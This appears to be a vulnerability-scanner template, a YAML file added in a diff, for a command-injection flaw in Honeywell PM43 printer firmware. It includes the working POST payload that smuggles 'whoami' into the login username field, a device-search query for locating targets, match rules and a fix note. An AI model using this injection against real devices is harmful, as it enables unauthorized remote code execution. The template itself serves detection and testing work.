@@ -1,0 +1,78 @@
+Id:
+VulnIde: 'vuln-Tss-0799-2'
+Name: 'H24-1Honeywell-PM43-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/loadfile.lp?pageid=Configure'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      username=h%0Awhoami%0A&userpassword=pass&login=Login
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+      nt authority\
+      authority\system
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】H24-1Honeywell-PM43-RCE
+
+  漏洞描述：
+
+  Honeywell PM43 P10.19.050004之前版本存在输入验证错误漏洞，攻击者可通过该漏洞在服务器端任意执行代码，写入后门，获取服务器权限，进而控制整个
+  web服务器
+  。
+
+  影响版本：
+
+  Honeywell Pm43_Firmware 
+
+  # 网站图片:
+
+  网络测绘:
+
+  # fofa语法：
+
+  钟馗之眼：app:"Honeywell PM43"
+
+  漏洞复现:
+
+  payload：
+
+  POST /loadfile.lp?pageid=Configure HTTP/1.1
+  Host: your-ip
+  Accept-Encoding: gzip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: application/x-www-form-urlencoded
+
+  username=h%0Awhoami%0A&userpassword=pass&login=Login
+
+  效果图:
+  【判定依据】载荷里执行的是 `whoami` 输出（Windows 账户名），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+  【已知边界】回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-17973）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
